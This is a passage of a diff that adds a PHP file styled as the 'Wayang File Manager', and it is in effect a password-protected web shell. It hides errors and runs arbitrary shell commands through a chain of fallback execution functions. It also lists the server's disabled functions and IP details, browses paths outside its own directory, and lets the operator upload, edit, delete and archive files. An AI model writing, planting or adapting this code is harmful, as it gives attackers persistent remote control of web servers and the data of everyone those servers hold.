@@ -1,0 +1,1759 @@
+<?php
+error_reporting(0);
+@ini_set('display_errors', '0');
+if (function_exists('date_default_timezone_set')) {
+    date_default_timezone_set('Asia/Jakarta');
+}
+session_start();
+
+define('WFM_PASS_HASH', '1ea8b3ac0640e44c27b3cb8a258a87f8');
+
+function wfm_login_page($err) {
+    header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
+    header('Pragma: no-cache');
+    $pv = phpversion();
+    $errBox = $err ? '<div class="err">Wrong password — try again.</div>' : '';
+    echo <<<HTML
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>B@K@W@lf</title>
+<link rel="icon" type="image/png" href="https://i.ibb.co.com/KzwK7Nzc/90440627-8850-4661-88f1-723a4b35c91d-removebg-preview.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Noto+Sans+Javanese&display=swap">
+<style>
+*{box-sizing:border-box;}
+html,body{margin:0;height:100%;}
+body{
+  font-family:-apple-system,"Segoe UI",system-ui,Roboto,"Helvetica Neue",Arial,sans-serif;
+  color:#e8eaf0;min-height:100vh;
+  display:flex;align-items:center;justify-content:center;
+  background-color:#0b0e14;
+  -webkit-font-smoothing:antialiased;
+}
+.card{
+  position:relative;z-index:2;
+  width:100%;max-width:360px;margin:16px;
+  background:rgba(19,24,36,.88);
+  border:1px solid rgba(201,162,39,.45);border-radius:16px;
+  padding:34px 28px 26px;text-align:center;
+  box-shadow:0 18px 50px rgba(0,0,0,.55),inset 0 0 0 1px rgba(232,197,82,.06);
+}
+.brand{margin-bottom:4px;}
+.logo{width:92px;height:92px;display:block;margin:0 auto 4px;filter:drop-shadow(0 6px 20px rgba(201,162,39,.4));animation:wfm-glow 4.5s ease-in-out infinite;}
+.name{font-family:"Javanese Text","Noto Sans Javanese","Segoe UI Historic",-apple-system,"Segoe UI",system-ui,sans-serif;font-weight:700;color:#e8c552;font-size:24px;letter-spacing:.3px;margin-top:6px;}
+.name small{display:block;font-weight:500;color:#8b93a7;font-size:10px;letter-spacing:3px;text-transform:uppercase;margin-top:4px;}
+.sub{color:#8b93a7;font-size:12.5px;margin:16px 0 20px;line-height:1.5;}
+label{display:block;text-align:left;font-size:11px;text-transform:uppercase;letter-spacing:1.2px;color:#6b7280;margin-bottom:7px;}
+input[type=password]{
+  width:100%;background:#0b0e14;color:#e8eaf0;border:1px solid #2b3547;border-radius:10px;
+  padding:12px 14px;font-size:14px;outline:none;transition:border-color .15s,box-shadow .15s;
+}
+input[type=password]:focus{border-color:#c9a227;box-shadow:0 0 0 3px rgba(201,162,39,.15);}
+.btn{
+  width:100%;margin-top:16px;border:1px solid rgba(201,162,39,.5);border-radius:10px;
+  background:linear-gradient(180deg,rgba(201,162,39,.2),rgba(201,162,39,.06));
+  color:#e8c552;font-weight:600;font-size:14px;padding:11px;cursor:pointer;transition:background .15s;
+}
+.btn:hover{background:linear-gradient(180deg,rgba(201,162,39,.3),rgba(201,162,39,.12));}
+.err{margin-top:14px;font-size:12.5px;color:#f3b6b6;background:rgba(224,85,85,.12);border:1px solid rgba(224,85,85,.4);border-radius:9px;padding:9px 12px;}
+.foot{margin-top:24px;font-size:11px;color:#6b7280;}
+.foot b{color:#c9a227;}
+.wayang-bg{position:fixed;inset:0;z-index:0;background:url('https://i.ibb.co.com/yn1jvVCZ/images.jpg') center/cover no-repeat;animation:none;}
+.wayang-veil{position:fixed;inset:0;z-index:1;background:linear-gradient(180deg,rgba(11,14,20,.68) 0%,rgba(11,14,20,.86) 100%);animation:wfm-flicker 7s ease-in-out infinite;}
+.embers{position:fixed;inset:0;z-index:3;overflow:hidden;pointer-events:none;}
+.ember{position:absolute;bottom:-14px;width:5px;height:5px;border-radius:50%;background:radial-gradient(circle,#ffe1a1 0%,rgba(201,162,39,.55) 55%,transparent 78%);box-shadow:0 0 9px 2px rgba(232,197,82,.45);animation:wfm-float linear infinite;}
+@keyframes wfm-kenburns{0%{transform:scale(1) translate(0,0);}100%{transform:scale(1.14) translate(-2%,1.5%);}}
+@keyframes wfm-float{0%{transform:translateY(0) scale(1);opacity:0;}8%{opacity:.9;}88%{opacity:.45;}100%{transform:translateY(-94vh) scale(.35);opacity:0;}}
+@keyframes wfm-flicker{0%,100%{opacity:.9;}20%{opacity:1;}40%{opacity:.86;}60%{opacity:.97;}80%{opacity:.88;}}
+@keyframes wfm-glow{0%,100%{filter:drop-shadow(0 6px 20px rgba(201,162,39,.4));}50%{filter:drop-shadow(0 6px 30px rgba(232,197,82,.7));}}
+</style>
+</head>
+<body>
+<div class="wayang-bg"></div>
+<div class="wayang-veil"></div>
+<div class="embers">
+  <span class="ember" style="left:6%;width:5px;height:5px;animation-duration:11s;animation-delay:0s;"></span>
+  <span class="ember" style="left:15%;width:4px;height:4px;animation-duration:13s;animation-delay:2s;"></span>
+  <span class="ember" style="left:24%;width:7px;height:7px;animation-duration:15s;animation-delay:5s;"></span>
+  <span class="ember" style="left:33%;width:4px;height:4px;animation-duration:10s;animation-delay:1s;"></span>
+  <span class="ember" style="left:42%;width:6px;height:6px;animation-duration:14s;animation-delay:7s;"></span>
+  <span class="ember" style="left:51%;width:4px;height:4px;animation-duration:12s;animation-delay:3s;"></span>
+  <span class="ember" style="left:60%;width:7px;height:7px;animation-duration:16s;animation-delay:9s;"></span>
+  <span class="ember" style="left:70%;width:5px;height:5px;animation-duration:11s;animation-delay:4s;"></span>
+  <span class="ember" style="left:80%;width:4px;height:4px;animation-duration:13s;animation-delay:6s;"></span>
+  <span class="ember" style="left:90%;width:6px;height:6px;animation-duration:15s;animation-delay:2s;"></span>
+</div>
+<form class="card" method="post" autocomplete="off">
+  <div class="brand">
+    <img 
+  class="logo" 
+  src="https://i.ibb.co.com/KzwK7Nzc/90440627-8850-4661-88f1-723a4b35c91d-removebg-preview.png" 
+  alt="Logo"
+  aria-hidden="true"
+    >
+    <div class="name">Wayang FM<small>File Manager</small></div>
+  </div>
+  <p class="sub">Enter your password to continue.</p>
+  <label for="pass">Password</label>
+  <input type="password" id="pass" name="wfm_pass" placeholder="&bull;&bull;&bull;&bull;&bull;&bull;&bull;&bull;" autofocus>
+  <button class="btn" type="submit">Login →</button>
+  $errBox
+  <div class="foot">PHP <b>$pv</b> · don't forget to rest</div>
+</form>
+</body>
+</html>
+HTML;
+}
+
+if (isset($_POST['wfm_logout'])) {
+    $_SESSION = array();
+    if (ini_get('session.use_cookies')) {
+        $p = session_get_cookie_params();
+        setcookie(session_name(), '', time() - 42000, $p['path'], $p['domain'], $p['secure'], $p['httponly']);
+    }
+    session_destroy();
+    header('Location: ' . strtok($_SERVER['REQUEST_URI'], '?'));
+    exit;
+}
+
+if (isset($_POST['wfm_pass'])) {
+    if (md5((string)$_POST['wfm_pass']) === WFM_PASS_HASH) {
+        session_regenerate_id(true);
+        $_SESSION['wfm_auth'] = true;
+        header('Location: ' . strtok($_SERVER['REQUEST_URI'], '?'));
+        exit;
+    }
+    wfm_login_page(true);
+    exit;
+}
+
+if (empty($_SESSION['wfm_auth'])) {
+    wfm_login_page(false);
+    exit;
+}
+
+$quotes = array(
+    'Patience has no limit, but mine is almost over.',
+    'Life is a mirror, but my tasks never end.',
+    'Slowly but surely, but the deadline is near.',
+    'Accept your fate, but the balance is still insufficient.',
+    'Don\'t be arrogant, don\'t be surprised, don\'t be startled... don\'t stress too much.',
+    'The patient have wide blessings, the stressed have long hair.',
+    'God never sleeps, but I haven\'t slept for three days.',
+    'Listen to your heart, but don\'t listen to your boss at 3 AM.',
+    'If you\'re tired, rest first. Don\'t forget the coffee.',
+    'Be mindful and careful, especially with files you\'re about to delete.'
+);
+$quote = $quotes[array_rand($quotes)];
+
+function human_size($bytes) {
+    $units = array('B', 'KB', 'MB', 'GB', 'TB');
+    $i = 0;
+    $b = (float)$bytes;
+    while ($b >= 1024 && $i < count($units) - 1) {
+        $b = $b / 1024;
+        $i++;
+    }
+    return round($b, 2) . ' ' . $units[$i];
+}
+
+function clean_path($base, $path) {
+    $full = realpath($base . DIRECTORY_SEPARATOR . $path);
+    if ($full === false) {
+        return false;
+    }
+    $realBase = realpath($base);
+    if (strpos($full, $realBase) !== 0) {
+        return false;
+    }
+    return $full;
+}
+
+function wfm_add_to_zip($zip, $base, $rel) {
+    $dh = @opendir($base);
+    if (!$dh) return;
+    while (($f = readdir($dh)) !== false) {
+        if ($f === '.' || $f === '..') continue;
+        $p = $base . DIRECTORY_SEPARATOR . $f;
+        $r = ($rel === '') ? $f : $rel . '/' . $f;
+        if (is_dir($p)) {
+            $zip->addEmptyDir($r);
+            wfm_add_to_zip($zip, $p, $r);
+        } else {
+            $zip->addFile($p, $r);
+        }
+    }
+    closedir($dh);
+}
+
+function wfm_add_to_zip_native($zip, $base, $rel) {
+    $dh = @opendir($base);
+    if (!$dh) return;
+    while (($f = readdir($dh)) !== false) {
+        if ($f === '.' || $f === '..') continue;
+        $p = $base . DIRECTORY_SEPARATOR . $f;
+        $r = ($rel === '') ? $f : $rel . '/' . $f;
+        if (is_dir($p)) {
+            $zip->addEmptyDir($r);
+            wfm_add_to_zip_native($zip, $p, $r);
+        } else {
+            $zip->addFile($p, $r);
+        }
+    }
+    closedir($dh);
+}
+
+function wfm_run_cmd($cmd, $cwd, &$code) {
+    $code = -1;
+    $isWin = (strtoupper(substr(PHP_OS, 0, 3)) === 'WIN');
+    if ($isWin) {
+        $cs = isset($_SERVER['COMSPEC']) ? $_SERVER['COMSPEC'] : 'cmd.exe';
+        $full = '"' . $cs . '" /c chcp 65001>nul & ' . $cmd . ' 2>&1';
+    } else {
+        $sh = '/bin/sh';
+        if (!@file_exists($sh)) { $sh = '/bin/bash'; }
+        $full = $sh . ' -c ' . escapeshellarg($cmd) . ' 2>&1';
+    }
+
+    if (function_exists('proc_open')) {
+        $desc = array(
+            0 => array('pipe', 'r'),
+            1 => array('pipe', 'w'),
+            2 => array('pipe', 'w'),
+        );
+        $proc = @proc_open($full, $desc, $pipes, $cwd);
+        if ($proc) {
+            @fclose($pipes[0]);
+            @stream_set_blocking($pipes[1], 0);
+            @stream_set_blocking($pipes[2], 0);
+            $out = '';
+            $start = time();
+            while (true) {
+                foreach (array(1, 2) as $idx) {
+                    if (isset($pipes[$idx]) && !feof($pipes[$idx])) {
+                        $chunk = @fread($pipes[$idx], 8192);
+                        if (is_string($chunk) && $chunk !== '') { $out .= $chunk; }
+                    }
+                }
+                $st = @proc_get_status($proc);
+                if (!$st || !$st['running']) {
+                    foreach (array(1, 2) as $idx) {
+                        if (isset($pipes[$idx]) && !feof($pipes[$idx])) {
+                            $chunk = @fread($pipes[$idx], 8192);
+                            if (is_string($chunk) && $chunk !== '') { $out .= $chunk; }
+                        }
+                    }
+                    if ($st) { $code = (int)$st['exitcode']; }
+                    break;
+                }
+                if (time() - $start > 30) {
+                    $out .= "\n[timeout 30 seconds - process terminated]";
+                    @proc_terminate($proc);
+                    $code = 124;
+                    break;
+                }
+                usleep(20000);
+            }
+            foreach ($pipes as $p) { if (is_resource($p)) { @fclose($p); } }
+            @proc_close($proc);
+            return str_replace("\r\n", "\n", $out);
+        }
+    }
+
+    $old = @getcwd();
+    if (!@chdir($cwd)) {
+        return '[failed to change directory to: ' . $cwd . ']';
+    }
+    if (function_exists('shell_exec')) {
+        $out = @shell_exec($full);
+        if (is_string($out)) {
+            $code = 0;
+            @chdir($old);
+            return str_replace("\r\n", "\n", $out);
+        }
+    }
+    if (function_exists('exec')) {
+        $arr = array();
+        @exec($full, $arr, $code);
+        @chdir($old);
+        return implode("\n", $arr);
+    }
+    if (function_exists('system')) {
+        ob_start();
+        @system($full, $code);
+        $out = ob_get_clean();
+        @chdir($old);
+        return str_replace("\r\n", "\n", $out);
+    }
+    if (function_exists('passthru')) {
+        ob_start();
+        @passthru($full, $code);
+        $out = ob_get_clean();
+        @chdir($old);
+        return str_replace("\r\n", "\n", $out);
+    }
+    @chdir($old);
+    return '[all execution functions (proc_open, shell_exec, exec, system, passthru) are disabled]';
+}
+
+header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
+header('Pragma: no-cache');
+
+$root = dirname(__FILE__);
+$isWinOS = (strtoupper(substr(PHP_OS, 0, 3)) === 'WIN');
+
+$rel = '';
+$abs = '';
+if (isset($_GET['p']) && is_string($_GET['p']) && $_GET['p'] !== '') {
+    $abs = str_replace('\\0', '', $_GET['p']);
+    $abs = trim(str_replace('\\', '/', $abs));
+    $abs = str_replace('/..', '', $abs);
+    $abs = str_replace('../', '', $abs);
+    $rr = @realpath($abs);
+    if ($rr !== false && is_dir($rr)) {
+        $abs = $rr;
+        if (strcasecmp($abs, $root) === 0 || stripos($abs, $root . DIRECTORY_SEPARATOR) === 0) {
+            $rel = trim(str_replace('\\', '/', substr($abs, strlen($root))), '/');
+            $abs = '';
+        }
+    } else {
+        $abs = '';
+    }
+}
+if ($abs === '') {
+    if (!isset($_GET['p'])) {
+        $rel = isset($_GET['dir']) ? $_GET['dir'] : '';
+        if ($rel !== '') {
+            @$rel = base64_decode($rel, true);
+            if ($rel === false) { $rel = ''; } else {
+                $rel = str_replace(array('..', "\\0"), '', $rel);
+                $rel = trim(str_replace('\\', '/', $rel), '/');
+            }
+        }
+    }
+    $current = clean_path($root, $rel);
+    if ($current === false || !is_dir($current)) {
+        $current = $root;
+        $rel = '';
+    }
+} else {
+    $current = $abs;
+    $rel = '';
+}
+
+function dir_param($relPath, $absPath, $root) {
+    if ($absPath !== '' && (strcasecmp($absPath, $root) !== 0 && stripos($absPath, $root . DIRECTORY_SEPARATOR) !== 0)) {
+        return '?p=' . urlencode($absPath);
+    }
+    return '?dir=' . urlencode(base64_encode($relPath));
+}
+
+$parentAbs = dirname($current);
+if ($rel !== '') {
+    $parts = explode('/', $rel);
+    array_pop($parts);
+    $parentRel = implode('/', $parts);
+} else {
+    $parentRel = '';
+}
+$parentUrl = dir_param($parentRel, $parentAbs, $root);
+
+$msg = '';
+$msgType = 'ok';
+
+if (isset($_POST['action'])) {
+    $action = $_POST['action'];
+
+    if ($action === 'term') {
+        header('Content-Type: application/json; charset=utf-8');
+        header('Cache-Control: no-store');
+        $cmdIn = isset($_POST['cmd']) ? (string)$_POST['cmd'] : '';
+        $cwdIn = isset($_POST['cwd']) ? (string)$_POST['cwd'] : '';
+        if ($cwdIn === '' || !is_dir($cwdIn)) { $cwdIn = $root; }
+        $r = @realpath($cwdIn);
+        $cwdIn = ($r !== false && is_dir($r)) ? $r : $root;
+        $cwdOut = $cwdIn;
+        $out = '';
+        $code = 0;
+        $trimmed = trim($cmdIn);
+        if ($trimmed !== '') {
+            if (preg_match('/^cd(?:\s+(.*))?$/i', $trimmed, $m)) {
+                $tgt = isset($m[1]) ? trim($m[1], " \t\"'") : '';
+                if ($tgt === '~' || $tgt === '') {
+                    $home = getenv('USERPROFILE');
+                    if ($home === false || $home === '') { $home = getenv('HOME'); }
+                    if ($home !== false && $home !== '') { $tgt = $home; }
+                }
+                if ($tgt !== '') {
+                    $try = $tgt;
+                    if (!preg_match('/^([A-Za-z]:[\\\/]|\\\\|\/)/', $tgt)) {
+                        $try = $cwdIn . DIRECTORY_SEPARATOR . $tgt;
+                    }
+                    $rr = @realpath($try);
+                    if ($rr !== false && is_dir($rr)) {
+                        $cwdOut = $rr;
+                    } else {
+                        $out = 'cd: ' . $tgt . ': directory not found';
+                        $code = 1;
+                    }
+                }
+            } else {
+                $out = wfm_run_cmd($trimmed, $cwdIn, $code);
+            }
+        }
+        $relDir = '';
+        if ($cwdOut === $root || strpos($cwdOut, $root . DIRECTORY_SEPARATOR) === 0) {
+            $relDir = substr($cwdOut, strlen($root));
+            $relDir = trim(str_replace('\\', '/', $relDir), '/');
+        }
+        echo json_encode(array('out' => $out, 'cwd' => $cwdOut, 'code' => (int)$code, 'dir' => $relDir));
+        exit;
+    }
+
+    if ($action === 'mkdir' && isset($_POST['name'])) {
+        $name = basename(str_replace(array('..', '/', '\\', "\0"), '', $_POST['name']));
+        if ($name !== '') {
+            if (@mkdir($current . DIRECTORY_SEPARATOR . $name)) {
+                $msg = 'Folder "' . htmlspecialchars($name) . '" created.';
+            } else {
+                $msg = 'Failed to create folder. Check permissions.';
+                $msgType = 'err';
+            }
+        }
+    }
+
+    // NEW FILE (no obfuscation)
+    if ($action === 'newfile' && isset($_POST['name'])) {
+        $name = basename(str_replace(array('..', '/', '\\', "\0"), '', $_POST['name']));
+        $content = isset($_POST['content']) ? $_POST['content'] : '';
+        
+        if ($name !== '') {
+            if (@file_put_contents($current . DIRECTORY_SEPARATOR . $name, $content) !== false) {
+                $msg = 'File "' . htmlspecialchars($name) . '" created.';
+            } else {
+                $msg = 'Failed to create file.';
+                $msgType = 'err';
+            }
+        }
+    }
+
+    if ($action === 'rename' && isset($_POST['old']) && isset($_POST['new'])) {
+        $old = basename(str_replace(array('..', "\0"), '', $_POST['old']));
+        $new = basename(str_replace(array('..', '/', '\\', "\0"), '', $_POST['new']));
+        $oldPath = clean_path($current, $old);
+        if ($oldPath !== false && $new !== '') {
+            if (@rename($oldPath, $current . DIRECTORY_SEPARATOR . $new)) {
+                $msg = 'Renamed to "' . htmlspecialchars($new) . '".';
+            } else {
+                $msg = 'Rename failed.';
+                $msgType = 'err';
+            }
+        }
+    }
+
+    if ($action === 'delete' && isset($_POST['name'])) {
+        $name = basename(str_replace(array('..', "\0"), '', $_POST['name']));
+        $target = clean_path($current, $name);
+        if ($target !== false) {
+            if (is_dir($target)) {
+                if (@rmdir($target)) {
+                    $msg = 'Folder deleted.';
+                } else {
+                    $msg = 'Folder not empty or cannot be deleted.';
+                    $msgType = 'err';
+                }
+            } else {
+                if (@unlink($target)) {
+                    $msg = 'File deleted.';
+                } else {
+                    $msg = 'Failed to delete file.';
+                    $msgType = 'err';
+                }
+            }
+        }
+        header('Location: ' . dir_param($rel, $abs, $root));
+        exit;
+    }
+
+    // SAVE (no obfuscation)
+    if ($action === 'save' && isset($_POST['name'])) {
+        $name = basename(str_replace(array('..', "\0"), '', $_POST['name']));
+        $target = clean_path($current, $name);
+        if ($target !== false && is_file($target)) {
+            $content = isset($_POST['content']) ? $_POST['content'] : '';
+            $content = str_replace("\r\n", "\n", $content);
+            
+            if (@file_put_contents($target, $content) !== false) {
+                $msg = 'File "' . htmlspecialchars($name) . '" saved.';
+            } else {
+                $msg = 'Failed to save file.';
+                $msgType = 'err';
+            }
+        }
+    }
+
+    if ($action === 'upload' && isset($_FILES['upfile'])) {
+        $files = $_FILES['upfile'];
+        $count = 0;
+        if (is_array($files['name'])) {
+            $total = count($files['name']);
+            for ($i = 0; $i < $total; $i++) {
+                if ($files['error'][$i] === 0) {
+                    $fname = basename(str_replace(array('..', "\0"), '', $files['name'][$i]));
+                    if (@move_uploaded_file($files['tmp_name'][$i], $current . DIRECTORY_SEPARATOR . $fname)) {
+                        $count++;
+                    }
+                }
+            }
+        }
+        $msg = $count . ' file(s) uploaded.';
+        if ($count === 0) {
+            $msgType = 'err';
+        }
+    }
+
+    $redirect_after_action = false;
+    if ($action === 'zip' && isset($_POST['name'])) {
+        $redirect_after_action = true;
+        $name = basename(str_replace(array('..', "\\0"), '', $_POST['name']));
+        $target = clean_path($current, $name);
+        if ($target !== false) {
+            $zipName = $name . '.zip';
+            $zipPath = $current . DIRECTORY_SEPARATOR . $zipName;
+            if (file_exists($zipPath)) {
+                $zipName = $name . '_' . date('Ymd_His') . '.zip';
+                $zipPath = $current . DIRECTORY_SEPARATOR . $zipName;
+            }
+            if (class_exists('ZipArchive')) {
+                $zip = new ZipArchive();
+                if ($zip->open($zipPath, ZipArchive::CREATE) === true) {
+                    if (is_dir($target)) {
+                        wfm_add_to_zip_native($zip, $target, $name);
+                    } else {
+                        $zip->addFile($target, $name);
+                    }
+                    $zip->close();
+                    $msg = 'Zipped as "' . htmlspecialchars($zipName) . '".';
+                } else {
+                    $msg = 'Failed to create zip.';
+                    $msgType = 'err';
+                }
+            } elseif (class_exists('PharData')) {
+                try {
+                    $zip = new PharData($zipPath, 0, null, Phar::ZIP);
+                    if (is_dir($target)) {
+                        $zip->addEmptyDir($name);
+                        wfm_add_to_zip($zip, $target, $name);
+                    } else {
+                        $zip->addFile($target, $name);
+                    }
+                    $msg = 'Zipped as "' . htmlspecialchars($zipName) . '".';
+                } catch (Exception $e) {
+                    @unlink($zipPath);
+                    $msg = 'Failed to create zip.';
+                    $msgType = 'err';
+                }
+            } else {
+                $msg = 'Zip not available (need ZipArchive or PharData).';
+                $msgType = 'err';
+            }
+        }
+    }
+
+    if ($action === 'unzip' && isset($_POST['name'])) {
+        $redirect_after_action = true;
+        $name = basename(str_replace(array('..', "\\0"), '', $_POST['name']));
+        $target = clean_path($current, $name);
+        if ($target !== false && is_file($target)) {
+            if (class_exists('ZipArchive')) {
+                $zip = new ZipArchive();
+                if ($zip->open($target) === true) {
+                    $zip->extractTo($current);
+                    $zip->close();
+                    $msg = 'Extracted "' . htmlspecialchars($name) . '".';
+                } else {
+                    $msg = 'Extraction failed (not a valid zip?).';
+                    $msgType = 'err';
+                }
+            } elseif (class_exists('PharData')) {
+                try {
+                    $zip = new PharData($target);
+                    $zip->extractTo($current, null, true);
+                    $msg = 'Extracted "' . htmlspecialchars($name) . '".';
+                } catch (Exception $e) {
+                    $msg = 'Extraction failed (not a valid zip?).';
+                    $msgType = 'err';
+                }
+            } else {
+                $msg = 'Unzip not available (need ZipArchive or PharData).';
+                $msgType = 'err';
+            }
+        }
+    }
+    
+    if (isset($redirect_after_action) ? $redirect_after_action : false) {
+        header('Location: ' . dir_param($rel, $abs, $root));
+        exit;
+    }
+}
+
+if (isset($_GET['download'])) {
+    $raw = $_GET['download'];
+    $decoded = @base64_decode($raw, true);
+    $name = basename(str_replace(array('..', "\0"), '', ($decoded !== false ? $decoded : $raw)));
+    $target = clean_path($current, $name);
+    if ($target !== false && is_file($target)) {
+        header('Content-Description: File Transfer');
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . $name . '"');
+        header('Content-Length: ' . filesize($target));
+        header('Pragma: public');
+        readfile($target);
+        exit;
+    }
+}
+
+$editFile = null;
+$editContent = '';
+if (isset($_GET['edit'])) {
+    $raw = $_GET['edit'];
+    $decoded = @base64_decode($raw, true);
+    $name = basename(str_replace(array('..', "\0"), '', ($decoded !== false ? $decoded : $raw)));
+    $target = clean_path($current, $name);
+    if ($target !== false && is_file($target) && filesize($target) < 2097152) {
+        $editFile = $name;
+        $editContent = file_get_contents($target);
+    }
+}
+
+$items = array();
+$dh = @opendir($current);
+if ($dh) {
+    while (($f = readdir($dh)) !== false) {
+        if ($f === '.' || $f === '..') {
+            continue;
+        }
+        $path = $current . DIRECTORY_SEPARATOR . $f;
+        $items[] = array(
+            'name' => $f,
+            'is_dir' => is_dir($path),
+            'size' => is_dir($path) ? 0 : filesize($path),
+            'time' => filemtime($path)
+        );
+    }
+    closedir($dh);
+}
+usort($items, function($a, $b) {
+    if ($a['is_dir'] !== $b['is_dir']) {
+        return $a['is_dir'] ? -1 : 1;
+    }
+    return strcasecmp($a['name'], $b['name']);
+});
+
+$crumbs = array();
+if ($rel !== '') {
+    $acc = '';
+    foreach (explode('/', $rel) as $p) {
+        if ($p === '') continue;
+        $acc = ($acc === '') ? $p : $acc . '/' . $p;
+        $crumbs[] = array('name' => $p, 'path' => $acc);
+    }
+}
+$parentRel = '';
+if ($rel !== '') {
+    $p = explode('/', $rel);
+    array_pop($p);
+    $parentRel = implode('/', $p);
+}
+
+function ico($id, $cls = '', $size = 18) {
+    $s = $size > 0 ? ' style="width:' . $size . 'px;height:' . $size . 'px;"' : '';
+    return '<svg class="i ' . $cls . '"' . $s . ' aria-hidden="true"><use href="#' . $id . '"></use></svg>';
+}
+
+function file_icon($name, $isDir) {
+    if ($isDir) return array('i-folder', 'c-folder');
+    $ext = strtolower(pathinfo($name, PATHINFO_EXTENSION));
+    $code  = array('php','html','htm','css','js','mjs','ts','tsx','jsx','py','rb','go','java','c','cpp','cs','h','sh','bat','cmd','ps1','vue','svelte','scss','less','json','xml','yml','yaml','ini','conf','toml','env','htaccess','gitignore','lock');
+    $image = array('jpg','jpeg','png','gif','svg','webp','ico','bmp','avif','heic');
+    $archive = array('zip','rar','tar','gz','tgz','7z','bz2','xz');
+    $doc  = array('pdf','doc','docx','txt','md','rtf','odt','tex','csv','tsv');
+    $sheet = array('xls','xlsx','ods','numbers');
+    $audio = array('mp3','wav','ogg','flac','aac','m4a','wma');
+    $video = array('mp4','mkv','mov','avi','webm','flv','wmv','m4v');
+    $data = array('sql','db','sqlite','dll','so','bin','dat','map','log');
+    if (in_array($ext, $image, true))   return array('i-image', 'c-image');
+    if (in_array($ext, $archive, true)) return array('i-archive', 'c-archive');
+    if (in_array($ext, $sheet, true))   return array('i-sheet', 'c-sheet');
+    if (in_array($ext, $audio, true))   return array('i-audio', 'c-audio');
+    if (in_array($ext, $video, true))   return array('i-video', 'c-video');
+    if (in_array($ext, $data, true))    return array('i-data', 'c-data');
+    if (in_array($ext, $doc, true))     return array('i-file-text', 'c-doc');
+    if (in_array($ext, $code, true))    return array('i-code', 'c-code');
+    return array('i-file', 'c-file');
+}
+
+function is_editable($name, $list) {
+    $ext = strtolower(pathinfo($name, PATHINFO_EXTENSION));
+    return in_array($ext, $list);
+}
+
+function list_subdirs($dir) {
+    static $skip = array('node_modules', 'vendor', 'storage', 'cache', 'tmp', '.git');
+    $out = array();
+    $dh = @opendir($dir);
+    if (!$dh) return $out;
+    $n = 0;
+    while (($f = readdir($dh)) !== false && $n < 300) {
+        if ($f === '.' || $f === '..' || $f[0] === '.') continue;
+        if (in_array($f, $skip, true)) continue;
+        $p = $dir . DIRECTORY_SEPARATOR . $f;
+        if (is_dir($p)) { $out[] = $f; $n++; }
+    }
+    closedir($dh);
+    sort($out, SORT_STRING | SORT_FLAG_CASE);
+    return $out;
+}
+
+function build_tree($dir, $depth) {
+    $node = array('children' => array());
+    if ($depth <= 0) return $node;
+    foreach (list_subdirs($dir) as $f) {
+        $node['children'][$f] = build_tree($dir . DIRECTORY_SEPARATOR . $f, $depth - 1);
+    }
+    return $node;
+}
+
+function render_tree($node, $rel, $currentRel) {
+    foreach ($node['children'] as $name => $child) {
+        $childRel = ($rel === '') ? $name : $rel . '/' . $name;
+        $hasChildren = !empty($child['children']);
+        $isOpen = ($currentRel === $childRel || strpos($currentRel, $childRel . '/') === 0);
+        $isCurrent = ($currentRel === $childRel);
+        echo '<li>';
+        if ($hasChildren) {
+            echo '<details' . ($isOpen ? ' open' : '') . '>';
+            echo '<summary class="tree-node' . ($isCurrent ? ' current' : '') . '">';
+            echo '<span class="tw">' . ico('i-chevron', 'tw-ico', 12) . '</span>';
+            echo ico('i-folder', 'c-folder', 16);
+            echo '<a href="' . dir_param($childRel, '', $GLOBALS['root']) . '">' . htmlspecialchars($name) . '</a>';
+            echo '</summary>';
+            echo '<ul>';
+            render_tree($child, $childRel, $currentRel);
+            echo '</ul>';
+            echo '</details>';
+        } else {
+            echo '<div class="tree-node leaf' . ($isCurrent ? ' current' : '') . '">';
+            echo '<span class="tw"></span>';
+            echo ico('i-folder', 'c-folder', 16);
+            echo '<a href="' . dir_param($childRel, '', $GLOBALS['root']) . '">' . htmlspecialchars($name) . '</a>';
+            echo '</div>';
+        }
+        echo '</li>';
+    }
+}
+
+$nDirs = 0; $nFiles = 0; $totalBytes = 0;
+foreach ($items as $it) {
+    if ($it['is_dir']) { $nDirs++; } else { $nFiles++; $totalBytes += $it['size']; }
+}
+
+$unameStr = function_exists('php_uname') ? php_uname() : 'unknown';
+$osType   = PHP_OS;
+$phpSelf  = isset($_SERVER['PHP_SELF']) ? $_SERVER['PHP_SELF'] : '';
+$srvSoft  = isset($_SERVER['SERVER_SOFTWARE']) ? $_SERVER['SERVER_SOFTWARE'] : '';
+$myIP     = '';
+if (isset($_SERVER['REMOTE_ADDR'])) { $myIP = $_SERVER['REMOTE_ADDR']; }
+$serverIP = '';
+if (isset($_SERVER['SERVER_ADDR'])) {
+    $serverIP = $_SERVER['SERVER_ADDR'];
+} elseif (function_exists('gethostbyname') && isset($_SERVER['HTTP_HOST'])) {
+    $h = preg_replace('/[^a-zA-Z0-9.\-]/', '', $_SERVER['HTTP_HOST']);
+    $t = @gethostbyname($h);
+    if ($t !== false && $t !== $h) { $serverIP = $t; }
+}
+$dfn = ini_get('disable_functions');
+$disabledList = array();
+if (is_string($dfn) && $dfn !== '') {
+    foreach (explode(',', $dfn) as $fn) {
+        $fn = trim($fn);
+        if ($fn !== '') { $disabledList[] = $fn; }
+    }
+}
+$disabledStr = count($disabledList) > 0 ? implode(', ', $disabledList) : 'none (all functions active)';
+
+$tree = build_tree($root, 3);
+$editableExt = array('php','html','htm','css','js','json','txt','md','sql','xml','ini','log','csv','yml','yaml','conf');
+$currentUrl = dir_param($rel, $abs, $root);
+?><!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Wayang File Manager</title>
+<link rel="icon" type="image/png" href="https://i.ibb.co.com/KzwK7Nzc/90440627-8850-4661-88f1-723a4b35c91d-removebg-preview.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Noto+Sans+Javanese&display=swap">
+<style>
+:root{
+  --bg:#0b0e14; --bg2:rgba(15,19,27,.85); --panel:rgba(19,24,36,.82); --panel2:rgba(26,32,48,.80);
